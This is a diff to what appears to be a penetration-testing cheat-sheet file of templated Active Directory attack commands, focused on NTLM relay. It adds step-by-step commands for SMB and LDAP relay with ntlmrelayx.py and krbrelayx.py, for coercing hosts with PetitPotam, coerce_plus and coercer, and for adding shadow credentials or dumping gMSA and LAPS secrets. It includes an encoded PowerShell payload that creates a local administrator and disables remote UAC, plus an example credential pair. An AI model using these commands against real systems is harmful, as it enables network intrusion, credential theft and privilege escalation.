@@ -111,18 +111,22 @@ responder -I {{NIC}} -Pv
 `
             },
             {
-                title: "SMB relay attack (responder, ntlmrelayx.py)",
-                description: "Relay captured authentications to hosts without SMB signing.",
+                title: "relay attacks (ntlmrelayx.py, nxc)",
+                description: "Relay captured authentications",
                 code_language: bash,
-                code: `# Requirements:
-# - Your machine is on the internal AD network
-# - Targets with SMB signing disabled (or enabled but not required)
-# - Responder's SMB/HTTP servers Off (ntlmrelayx needs those ports)
+                code: ``,
+                command_list: [
+                    {
+                        "description": "SMB relay (SMB signing not enforced)",
+                        "command": `# Requirements:
+# Your machine is on the internal AD network
+# Targets with SMB signing disabled (or enabled but not required)
+# Responder's SMB/HTTP servers Off (ntlmrelayx needs those ports)
 
 # Reference: https://tcm-sec.com/smb-relay-attacks-and-how-to-prevent-them/
 
 # 1. Check SMB signing (not required = relayable)
-nmap --script=smb2-security-mode.nse -p445 {{RHOST}}
+nxc smb {{RHOST}}
 
 # 2. Put all relayable hosts in targets.txt, one IP address per line
 # Note: nxc --gen-relay-list (Preparation) does this for a subnet
@@ -138,7 +142,68 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server # this will dum
 # 4a. Or run a command: adds local admin tempUserG:DiffPword951
 # and disables remote UAC (LocalAccountTokenFilterPolicy=1)
 sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=="`
+                    },
+                    {
+                        "description": "SMB relay (SMB signing enforced - SEPT 2026)",
+                        "command": `# 1. Requires two accounts (https://github.com/aas-n/reauthx)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M reauth_swap -o PROBE_USER=user2 PROBE_PASS=Password2
+python3 patchcheck.py '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}@{{RHOST}}' --probe 'user2:Passw0rd2'
+
+# 2. Create the variable on the same host you're coercing from
+NAME="$(python3 coerce_name.py {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} --mode unicode --raw)"
+
+# 3. Add the DNS record to the DC
+bloodyAD -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}.{{ROOTDNS}}' --host '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' add dnsRecord "$NAME" {{LHOST}}
+
+# 4. Setup the relay to the target
+python3 krbrelayx.py -t smb://{{RHOST}} --reauth-bypass '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}'
+
+# 5. Coerce the target (forcefully authenticate)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam
+
+# option 2 for relaying
+ntlmrelayx.py -t ldap://172.16.5.5 --reauth-bypass 'inlanefreight/adunn:SyncMaster757' -smb2support --shadow-credentials
+ntlmrelayx.py -t smb://172.16.5.5 --reauth-bypass 'inlanefreight/adunn:SyncMaster757' -smb2support `
+                    },
+                    {
+                        "description": "LDAP(s) coercion relay",
+                        "command": `# 1. Check if the target DC has signing/ channel bind disabled
+nxc ldap {{RHOST}}
+
+# 2. Check if the computer account you want to authenticate as, can be coerced
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus
+
+# 3. If the account can be coerced, setup ntlmrelayx.py to ldap(s)
+ntlmrelayx.py -debug -t ldap://{{RHOST}} -smb2support --remove-sign-seal --shadow-credentials 
+
+# OPTIONAL:
+# --dump-gmsa 
+# --dump-laps 
+
+# 4. Start the coercion attack
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus -o L={{LHOST}}`
+                    },
+                    {
+                        "description": "http(s) coercion to ldap(s)",
+                        "command": `# 1. Check if the target DC has signing/ channel bind disabled
+nxc ldap {{RHOST}}
+
+# 2. Check if the computer account you want to authenticate as, can be coerced
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M webdav
+
+# 3. If the account can be coerced, setup ntlmrelayx.py to ldap(s)
+ntlmrelayx.py -debug -t ldap://{{RHOST}} -smb2support --remove-sign-seal --shadow-credentials 
+
+# OPTIONAL:
+# --dump-gmsa
+# --dump-laps
+
+# 4. Start the coercion attack
+coercer coerce -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' --auth-type http -t {{RHOST}} -l {{LHOST}}`
+                    }
+                ]
             },
+
             {
                 title: "NTLMv2 hash theft via writable share (ntlm_theft, responder)",
                 description: "Drop hash-stealing files on a writable share and capture NTLMv2 hashes.",
@@ -471,24 +536,6 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_autologin -M gpp_pa
 
 # 3. Check if you have tombstone permissions (restore deleted AD object)
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M tombstone -o ACTION=query`
-                    },
-                    {
-                        "description": "Bypass SMB signing",
-                        "command": `# 1. Requires two accounts (https://github.com/aas-n/reauthx)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M reauth_swap -o PROBE_USER=user2 PROBE_PASS=Password2
-python3 patchcheck.py '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}@{{RHOST}}' --probe 'user2:Passw0rd2'
-
-# 2. Create the variable on the same host you're coercing from
-NAME="$(python3 coerce_name.py {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} --mode unicode --raw)"
-
-# 3. Add the DNS record to the DC
-bloodyAD -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}.{{ROOTDNS}}' --host '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' add dnsRecord "$NAME" {{LHOST}}
-
-# 4. Setup the relay to the target
-python3 krbrelayx.py -t smb://{{RHOST}} --reauth-bypass '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}'
-
-# 5. Coerce the target (forcefully authenticate)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam`
                     },
                     {
                         "description": "BadSuccessor",
